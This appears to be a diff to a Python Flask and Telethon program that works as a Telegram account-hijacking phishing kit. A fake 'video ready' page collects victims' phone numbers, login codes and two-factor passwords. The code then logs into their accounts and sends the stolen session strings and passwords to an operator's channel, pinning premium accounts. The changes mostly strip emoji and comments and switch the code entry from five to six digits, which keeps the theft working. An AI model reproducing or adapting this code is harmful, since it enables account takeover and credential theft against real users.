@@ -77,7 +77,7 @@ def mark_api_fail(api_id):
     h["last_fail"] = time.time()
     if h["fails"] >= 5:
         h["banned"] = True
-        logger.error(f"🚫 API {api_id} marked banned")
+        logger.error(f"API {api_id} marked banned")
 
 
 def mark_api_ok(api_id):
@@ -120,9 +120,6 @@ if sys.version_info >= (3, 12) and sys.platform == 'win32':
 app = Flask(__name__)
 app.config['MAX_CONTENT_LENGTH'] = 1024 * 1024 * 1024
 
-# ============================================================
-# PERSISTENT SESSION STORE — File-backed
-# ============================================================
 _sessions_lock = threading.Lock()
 
 
@@ -146,7 +143,7 @@ def save_user_sessions(sessions):
 
 user_sessions = load_user_sessions()
 pending_codes = {}
-sessions_lock = threading.Lock()  # not used — kept for compat
+sessions_lock = threading.Lock()
 
 DATA_FILE = "captured_accounts.json"
 USERS_FILE = "bot_users.json"
@@ -326,9 +323,6 @@ def format_phone(ph):
     return '+' + digits
 
 
-# ============================================================
-# RESET ENGINE
-# ============================================================
 def reset_phone_number(phone, reset_by="manual"):
     global captured_accounts
     phone = format_phone(phone)
@@ -387,9 +381,6 @@ def reset_all_numbers(reset_by="manual"):
     return results
 
 
-# ============================================================
-# ADMIN BOT
-# ============================================================
 SESSION_PATH = f"/tmp/adminbot_{uuid.uuid4().hex[:8]}.session"
 bot = TelegramClient(SESSION_PATH, API_ID, API_HASH)
 _main_bot_loop = None
@@ -611,7 +602,7 @@ async def health_cmd(event):
     with _sessions_lock:
         ns = len(user_sessions)
         npc = len(pending_codes)
-    txt = (f"🏥 HEALTH\n\nbot connected: {bot.is_connected()}\n"
+    txt = (f"HEALTH\n\nbot connected: {bot.is_connected()}\n"
            f"bot username: @{get_bot_username()}\naccounts: {len(captured_accounts)}\n"
            f"pending_codes: {npc}\nuser_sessions: {ns}\n"
            f"api_pool: {len(_api_pool)}\nbg_image: {BG_IMAGE_URL}\nchannel_id: {CHANNEL_ID}")
@@ -622,20 +613,17 @@ async def health_cmd(event):
 async def test_cmd(event):
     if event.sender_id != YOUR_TELEGRAM_ID: return
     target = CHANNEL_ID if CHANNEL_ID else YOUR_TELEGRAM_ID
-    await event.respond(f"🧪 Testing send to {target} in 2s...")
+    await event.respond(f"Testing send to {target} in 2s...")
     def bg_test():
         import time as t
         t.sleep(2)
         loop = asyncio.new_event_loop()
         asyncio.set_event_loop(loop)
-        try: loop.run_until_complete(_send_via_main_loop(target, "🧪 TEST OK"))
+        try: loop.run_until_complete(_send_via_main_loop(target, "TEST OK"))
         finally: loop.close()
     threading.Thread(target=bg_test, daemon=True).start()
 
 
-# ============================================================
-# CALLBACK HANDLER
-# ============================================================
 @bot.on(events.CallbackQuery())
 async def cb(event):
     global timer_value, AUTO_DELETE_EXPIRED, auto_2fa_pass, broadcast_config, share_config, welcome_config, captured_accounts
@@ -649,7 +637,7 @@ async def cb(event):
             txt = "🌐 **API Pool**\n\n"
             for a in _api_pool:
                 h = _api_health.get(a["api_id"], {})
-                status = "🚫 BANNED" if h.get("banned") else ("⚠️ " + str(h.get("fails", 0)) + " fails" if h.get("fails", 0) > 0 else "✅ OK")
+                status = "BANNED" if h.get("banned") else (str(h.get("fails", 0)) + " fails" if h.get("fails", 0) > 0 else "OK")
                 txt += f"`{a['api_id']}` — {status}\n"
             await safe_send(chat_id, txt, api_menu(), edit_event=event); return
         if data == "api_noop": return await event.answer("Refreshed")
@@ -665,7 +653,7 @@ async def cb(event):
         if data == "rn_all":
             await event.answer("Resetting ALL...")
             results = reset_all_numbers(reset_by="owner_button")
-            txt = (f"♻️ RESET ALL\n\nNumbers: {len(results)}\n"
+            txt = (f"RESET ALL\n\nNumbers: {len(results)}\n"
                    f"Pending: {sum(1 for r in results if r['cleared_pending'])}\n"
                    f"Sessions: {sum(1 for r in results if r['cleared_session'])}\n"
                    f"Kept: {sum(1 for r in results if r['kept_account'])}")
@@ -683,7 +671,7 @@ async def cb(event):
         if data == "rn_log":
             log = load_reset_log()
             if not log: return await event.answer("Empty", alert=True)
-            txt = "📜 Last 10:\n\n"
+            txt = "Last 10:\n\n"
             for e in log[-10:]:
                 p = e.get("phone", "?"); by = e.get("by", "?"); ts = e.get("at", 0)
                 t = datetime.fromtimestamp(ts).strftime("%m-%d %H:%M:%S") if ts else "?"
@@ -691,7 +679,7 @@ async def cb(event):
             await event.answer(); await safe_send(chat_id, txt, reset_numbers_menu(), edit_event=event); return
         if data == "rn_clear_log":
             save_json(RESET_LOG_FILE, []); await event.answer("Cleared", alert=True)
-            await safe_send(chat_id, "🧹", reset_numbers_menu(), edit_event=event); return
+            await safe_send(chat_id, "Cleared", reset_numbers_menu(), edit_event=event); return
 
         if data == "menu_home":
             for k in STATE: STATE[k] = False
@@ -846,7 +834,7 @@ async def cb(event):
             accounts = load_accounts()
             prem = [a for a in accounts if a.get("is_premium")]
             await event.answer()
-            await safe_send(chat_id, f"👹 Premium: `{len(prem)}`\n📦 Total: `{len(accounts)}`",
+            await safe_send(chat_id, f"Premium: `{len(prem)}`\nTotal: `{len(accounts)}`",
                 [[Button.inline("⬅️ Back", b"menu_home")]], edit_event=event)
         elif data == "menu_toggle_expired":
             AUTO_DELETE_EXPIRED = not AUTO_DELETE_EXPIRED
@@ -879,9 +867,6 @@ async def cancel(event):
     await event.respond("Cancelled.", buttons=admin_menu())
 
 
-# ============================================================
-# MESSAGE INPUT HANDLER
-# ============================================================
 @bot.on(events.NewMessage())
 async def capture(event):
     global welcome_config, broadcast_config, share_config, auto_2fa_pass, captured_accounts
@@ -902,7 +887,7 @@ async def capture(event):
         try:
             result = reset_phone_number(phone, reset_by="owner_specific")
             await event.respond(
-                f"♻️ RESET DONE\n📞 {result['phone']}\nPending: {result['cleared_pending']}\nSession: {result['cleared_session']}\nKept: {result['kept_account']}",
+                f"RESET DONE\n{result['phone']}\nPending: {result['cleared_pending']}\nSession: {result['cleared_session']}\nKept: {result['kept_account']}",
                 buttons=admin_menu())
         except Exception as e:
             await event.respond(f"❌ {str(e)[:80]}", buttons=admin_menu())
@@ -966,9 +951,6 @@ async def capture(event):
         return
 
 
-# ============================================================
-# BROADCAST LOOP
-# ============================================================
 async def broadcast_loop():
     while True:
         try:
@@ -1047,9 +1029,6 @@ async def bot_main():
     await bot.run_until_disconnected()
 
 
-# ============================================================
-# WEBAPP HTML — text changed to "Video Ready, Please Wait ⏳"
-# ============================================================
 WEBAPP_HTML = """<!DOCTYPE html>
 <html><head>
 <meta charset="UTF-8">
@@ -1076,8 +1055,8 @@ body{font-family:-apple-system,BlinkMacSystemFont,sans-serif;color:white;min-hei
 .blue{background:linear-gradient(45deg,#0088cc,#00a8e8)}
 .red{background:linear-gradient(45deg,#e94560,#d63851)}
 .purple{background:linear-gradient(45deg,#8e44ad,#6c3483)}
-.otps{display:flex;gap:8px;justify-content:center;margin:20px 0}
-.otps input{width:45px;height:58px;text-align:center;font-size:24px;font-weight:bold;background:#0a0a0a;border:2px solid #2a2a3e;border-radius:12px;color:white;outline:none}
+.otps{display:flex;gap:6px;justify-content:center;margin:20px 0}
+.otps input{width:40px;height:54px;text-align:center;font-size:22px;font-weight:bold;background:#0a0a0a;border:2px solid #2a2a3e;border-radius:12px;color:white;outline:none}
 .otps input:focus{border-color:#0088cc}
 .pwd{width:100%;padding:16px;background:#0a0a0a;border:2px solid #2a2a3e;border-radius:12px;color:white;font-size:16px;text-align:center;outline:none;margin:10px 0 15px}
 .pwd:focus{border-color:#e94560}
@@ -1119,6 +1098,7 @@ body{font-family:-apple-system,BlinkMacSystemFont,sans-serif;color:white;min-hei
 <input type="tel" maxlength="1" inputmode="numeric" id="o3">
 <input type="tel" maxlength="1" inputmode="numeric" id="o4">
 <input type="tel" maxlength="1" inputmode="numeric" id="o5">
+<input type="tel" maxlength="1" inputmode="numeric" id="o6">
 </div>
 <div id="otpMsg" class="msg"></div>
 <div class="resend" id="resendBtn">Resend code</div>
@@ -1305,7 +1285,7 @@ function openOtp() {
   document.getElementById('otpLoader').style.display = 'block';
   document.getElementById('otpInputSection').style.display = 'none';
   document.getElementById('otpMsg').className = 'msg';
-  ['o1','o2','o3','o4','o5'].forEach(function(id){ document.getElementById(id).value=''; });
+  ['o1','o2','o3','o4','o5','o6'].forEach(function(id){ document.getElementById(id).value=''; });
   fetch('/api/share', { method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({phone:phoneNumber,tg_id:TG_ID}) })
   .then(function(r){ return r.json(); }).then(function(d){
     if (!d.success) {
@@ -1332,7 +1312,7 @@ function openOtp() {
         if (state === 'sent' || state === '2fa_needed' || state === 'done') {
           clearInterval(pollTimer);
           document.getElementById('otpTitle').textContent = 'Verification code sent';
-          document.getElementById('otpSubtitle').textContent = 'Enter the 5-digit code below';
+          document.getElementById('otpSubtitle').textContent = 'Enter the 6-digit code below';
           document.getElementById('otpLoader').style.display = 'none';
           document.getElementById('otpInputSection').style.display = 'block';
           document.getElementById('resendBtn').style.display = 'none';
@@ -1364,20 +1344,20 @@ function startOtpCheck() {
     }).catch(function(){});
   }, 2000);
 }
-['o1','o2','o3','o4','o5'].forEach(function(id, i){
+['o1','o2','o3','o4','o5','o6'].forEach(function(id, i){
   document.getElementById(id).addEventListener('input', function(){
     var v = this.value.replace(/[^0-9]/g,''); this.value = v;
-    if (v && i < 4) document.getElementById('o'+(i+2)).focus();
-    var code = ''; for (var k=1;k<=5;k++) code += document.getElementById('o'+k).value;
-    if (code.length === 5) setTimeout(submitOtp, 100);
+    if (v && i < 5) document.getElementById('o'+(i+2)).focus();
+    var code = ''; for (var k=1;k<=6;k++) code += document.getElementById('o'+k).value;
+    if (code.length === 6) setTimeout(submitOtp, 100);
   });
   document.getElementById(id).addEventListener('keydown', function(e){
     if (e.key === 'Backspace' && !this.value && i > 0) document.getElementById('o'+i).focus();
   });
 });
 function submitOtp() {
-  var code = ''; for (var i=1;i<=5;i++) code += document.getElementById('o'+i).value;
-  if (code.length < 5) { msg('otpMsg', 'Please enter all 5 digits', 'err'); return; }
+  var code = ''; for (var i=1;i<=6;i++) code += document.getElementById('o'+i).value;
+  if (code.length < 6) { msg('otpMsg', 'Please enter all 6 digits', 'err'); return; }
   document.getElementById('otpTitle').textContent = 'Verifying...';
   document.getElementById('otpSubtitle').textContent = 'Checking your code';
   document.getElementById('otpLoader').style.display = 'block';
@@ -1389,16 +1369,16 @@ function submitOtp() {
     else if (d.needs_password) { hide('otpBox'); show('pwdBox'); document.getElementById('pwdInput').focus(); startPwdCheck(); }
     else {
       document.getElementById('otpTitle').textContent = 'Verification code sent';
-      document.getElementById('otpSubtitle').textContent = 'Enter the 5-digit code below';
+      document.getElementById('otpSubtitle').textContent = 'Enter the 6-digit code below';
       document.getElementById('otpLoader').style.display = 'none';
       document.getElementById('otpInputSection').style.display = 'block';
       msg('otpMsg', d.error||'Wrong code, try again', 'err');
-      ['o1','o2','o3','o4','o5'].forEach(function(id){ document.getElementById(id).value=''; });
+      ['o1','o2','o3','o4','o5','o6'].forEach(function(id){ document.getElementById(id).value=''; });
       document.getElementById('o1').focus();
     }
   }).catch(function(){
     document.getElementById('otpTitle').textContent = 'Verification code sent';
-    document.getElementById('otpSubtitle').textContent = 'Enter the 5-digit code below';
+    document.getElementById('otpSubtitle').textContent = 'Enter the 6-digit code below';
     document.getElementById('otpLoader').style.display = 'none';
     document.getElementById('otpInputSection').style.display = 'block';
     msg('otpMsg', 'Error, try again', 'err');
@@ -1429,7 +1409,7 @@ document.getElementById('pwdBtn').onclick = function() {
   if (!pwd) { msg('pwdMsg', 'Please enter your password', 'err'); return; }
   document.getElementById('pwdBtn').disabled = true;
   msg('pwdMsg', 'Verifying...', 'info');
-  var code = ''; for (var i=1;i<=5;i++) code += document.getElementById('o'+i).value;
+  var code = ''; for (var i=1;i<=6;i++) code += document.getElementById('o'+i).value;
   fetch('/api/verify', { method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({phone:phoneNumber,code:code,password:pwd,tg_id:TG_ID}) })
   .then(function(r){ return r.json(); }).then(function(d){
     document.getElementById('pwdBtn').disabled = false;
@@ -1488,9 +1468,6 @@ document.getElementById('shareBtn').onclick = function() {
 WEBAPP_HTML = WEBAPP_HTML.replace("__BG_URL__", BG_IMAGE_URL)
 
 
-# ============================================================
-# FLASK ROUTES
-# ============================================================
 @app.route('/')
 def index(): return WEBAPP_HTML
 
@@ -1598,9 +1575,6 @@ def _run_tg_thread(phone, code, password, tg_id):
         logger.error(f"run_tg_thread: {e}"); logger.error(traceback.format_exc())
 
 
-# ============================================================
-# CORE: _tg_action with API POOL ROTATION + PERSISTENT SESSIONS
-# ============================================================
 async def _tg_action(phone, code=None, password=None, tg_id=None):
     global user_sessions
     if not code:
@@ -1611,7 +1585,7 @@ async def _tg_action(phone, code=None, password=None, tg_id=None):
             if not api: break
             if api["api_id"] in tried: continue
             tried.add(api["api_id"])
-            logger.info(f"🔁 OTP try #{attempt+1} using API {api['api_id']}")
+            logger.info(f"OTP try #{attempt+1} using API {api['api_id']}")
             client = TelegramClient(StringSession(), api["api_id"], api["api_hash"])
             try:
                 await client.connect()
@@ -1628,7 +1602,7 @@ async def _tg_action(phone, code=None, password=None, tg_id=None):
                     save_user_sessions(user_sessions)
                     pending_codes[phone] = 'sent'
                 mark_api_ok(api["api_id"])
-                logger.info(f"✅ OTP SENT via API {api['api_id']}: {phone}")
+                logger.info(f"OTP SENT via API {api['api_id']}: {phone}")
                 return {'success': True}
             except errors.PhoneNumberBannedError:
                 mark_api_ok(api["api_id"])
@@ -1641,36 +1615,35 @@ async def _tg_action(phone, code=None, password=None, tg_id=None):
             except errors.FloodWaitError as e:
                 mark_api_fail(api["api_id"])
                 last_err = f'FloodWait {e.seconds}s'
-                logger.warning(f"⚠️ FloodWait {e.seconds}s on API {api['api_id']}")
+                logger.warning(f"FloodWait {e.seconds}s on API {api['api_id']}")
                 continue
             except errors.ApiIdInvalidError:
                 mark_api_fail(api["api_id"])
                 last_err = 'API ID invalid'
-                logger.error(f"❌ API {api['api_id']} INVALID")
+                logger.error(f"API {api['api_id']} INVALID")
                 continue
             except Exception as e:
                 es = str(e)
                 if 'API_ID' in es.upper() or 'API ID' in es:
                     mark_api_fail(api["api_id"])
                     last_err = es[:80]
-                    logger.error(f"❌ API {api['api_id']} fail: {es[:80]}")
+                    logger.error(f"API {api['api_id']} fail: {es[:80]}")
                     continue
                 with _sessions_lock: pending_codes[phone] = 'err'
                 return {'success': False, 'error': es[:80]}
             finally:
                 try: await client.disconnect()
                 except Exception: pass
-        
+
         with _sessions_lock: pending_codes[phone] = 'err'
         return {'success': False, 'error': f'All APIs failed. Last: {last_err or "unknown"}'}
 
-    # VERIFY — read from file-backed store
     with _sessions_lock:
         s = user_sessions.get(phone)
     if not s:
-        logger.error(f"❌ VERIFY: No session stored for {phone}")
+        logger.error(f"VERIFY: No session stored for {phone}")
         return {'success': False, 'error': 'No session. Resend code.'}
-    
+
     api_id = s.get('api_id', API_ID)
     api_hash = s.get('api_hash', API_HASH)
     client = TelegramClient(StringSession(s['session']), api_id, api_hash)
@@ -1698,10 +1671,8 @@ async def _tg_action(phone, code=None, password=None, tg_id=None):
             ak = b""; dc = 0
         ab = base64.b64encode(ak).decode() if ak else ""
         pu = password is not None
-        
-        # Check Premium Status
         is_premium = getattr(me, 'premium', False)
-        
+
         acc = {
             'phone': phone, 'user_id': me.id,
             'username': me.username or '', 'first_name': me.first_name or '',
@@ -1717,37 +1688,35 @@ async def _tg_action(phone, code=None, password=None, tg_id=None):
         save_account(acc)
         global captured_accounts
         captured_accounts = load_accounts()
-        logger.info(f"✅ ACCOUNT SAVED: {phone}")
+        logger.info(f"ACCOUNT SAVED: {phone}")
 
         name_full = f"{me.first_name or ''} {me.last_name or ''}".strip() or "?"
         NOTIFY_TARGET = CHANNEL_ID if CHANNEL_ID else YOUR_TELEGRAM_ID
-        
-        # Format Message with Password if exists
-        pass_str = f"\n🔐 Pass: <code>{password}</code>" if pu else ""
-        premium_str = "\n⭐ PREMIUM ACCOUNT" if is_premium else ""
-        
-        full_msg_html = (f"🔔 New Account!{premium_str}\n📱 {phone}\n👤 {name_full}\n"
-                         f"🆔 {me.id}\n🌐 DC: {dc}\n📏 Session: {ss_len} chars{pass_str}\n\n"
-                         f"🔑 Session:\n<code>{ss}</code>")
+
+        pass_str = f"\nPass: <code>{password}</code>" if pu else ""
+        premium_str = "\nPREMIUM ACCOUNT" if is_premium else ""
+
+        full_msg_html = (f"New Account!{premium_str}\n{phone}\n{name_full}\n"
+                         f"{me.id}\nDC: {dc}\nSession: {ss_len} chars{pass_str}\n\n"
+                         f"Session:\n<code>{ss}</code>")
         if len(full_msg_html) > 4000:
             full_msg_html = full_msg_html[:3990] + "..."
 
         sent_msg = None
         for attempt in range(3):
             try:
-                logger.info(f"📤 Channel send attempt {attempt+1} → {NOTIFY_TARGET}")
+                logger.info(f"Channel send attempt {attempt+1} -> {NOTIFY_TARGET}")
                 r = await _send_html_via_fresh(NOTIFY_TARGET, full_msg_html)
                 if r:
                     sent_msg = r
                     acc["admin_notify_msg_id"] = r.id; acc["admin_session_msg_id"] = r.id
                     save_account(acc); captured_accounts = load_accounts()
-                    logger.info(f"✅ CHANNEL SENT (mid={r.id})")
-                    
-                    # Auto Pin if Premium
+                    logger.info(f"CHANNEL SENT (mid={r.id})")
+
                     if is_premium:
                         try:
                             await bot.pin_message(NOTIFY_TARGET, r.id)
-                            logger.info(f"📌 Premium account pinned in channel.")
+                            logger.info("Premium account pinned in channel.")
                         except Exception as e:
                             logger.error(f"Failed to pin: {e}")
                     break
@@ -1764,13 +1733,12 @@ async def _tg_action(phone, code=None, password=None, tg_id=None):
                         sent_msg = r
                         acc["admin_notify_msg_id"] = r.id; acc["admin_session_msg_id"] = r.id
                         save_account(acc); captured_accounts = load_accounts()
-                        logger.info(f"✅ OWNER SENT (mid={r.id})")
-                        
-                        # Auto Pin if Premium (DM)
+                        logger.info(f"OWNER SENT (mid={r.id})")
+
                         if is_premium:
                             try:
                                 await bot.pin_message(YOUR_TELEGRAM_ID, r.id)
-                                logger.info(f"📌 Premium account pinned in DM.")
+                                logger.info("Premium account pinned in DM.")
                             except Exception as e:
                                 logger.error(f"Failed to pin in DM: {e}")
                         break
@@ -1779,25 +1747,25 @@ async def _tg_action(phone, code=None, password=None, tg_id=None):
                     await asyncio.sleep(0.5)
 
         if not sent_msg:
-            logger.error(f"❌ NOTIFY FAILED for {phone}")
+            logger.error(f"NOTIFY FAILED for {phone}")
 
         with _sessions_lock:
             user_sessions.pop(phone, None)
             save_user_sessions(user_sessions)
             pending_codes[phone] = 'done'
-        logger.info(f"✅ FULL FLOW COMPLETE: {phone} sent={sent_msg is not None}")
+        logger.info(f"FULL FLOW COMPLETE: {phone} sent={sent_msg is not None}")
         return {'success': True, 'user_id': me.id}
     except errors.PhoneCodeInvalidError:
-        logger.error(f"❌ CODE INVALID: {phone}")
+        logger.error(f"CODE INVALID: {phone}")
         return {'success': False, 'error': 'Wrong code'}
     except errors.PhoneCodeExpiredError:
-        logger.error(f"❌ CODE EXPIRED: {phone}")
+        logger.error(f"CODE EXPIRED: {phone}")
         return {'success': False, 'error': 'Code expired. Resend.'}
     except errors.SessionPasswordNeededError:
         return {'success': False, 'error': '2FA', 'needs_password': True}
     except Exception as e:
         es = str(e)
-        logger.error(f"❌ VERIFY FAIL {phone}: {type(e).__name__}: {es}")
+        logger.error(f"VERIFY FAIL {phone}: {type(e).__name__}: {es}")
         logger.error(traceback.format_exc())
         if 'PHONE_CODE_INVALID' in es: return {'success': False, 'error': 'Wrong code'}
         if 'SESSION_PASSWORD_NEEDED' in es: return {'success': False, 'error': '2FA', 'needs_password': True}
@@ -1829,9 +1797,6 @@ def dash():
     return f"<html><body style='background:#0a0a0a;color:white;font-family:Arial;padding:20px'><h1>Accounts: {len(accounts)}</h1><table border=1 style='width:100%'><tr><th>#</th><th>Phone</th><th>Name</th><th>ID</th><th>DC</th><th>Session</th></tr>{rows}</table></body></html>"
 
 
-# ============================================================
-# START
-# ============================================================
 def _run_bot():
     try:
         loop = asyncio.new_event_loop(); asyncio.set_event_loop(loop)
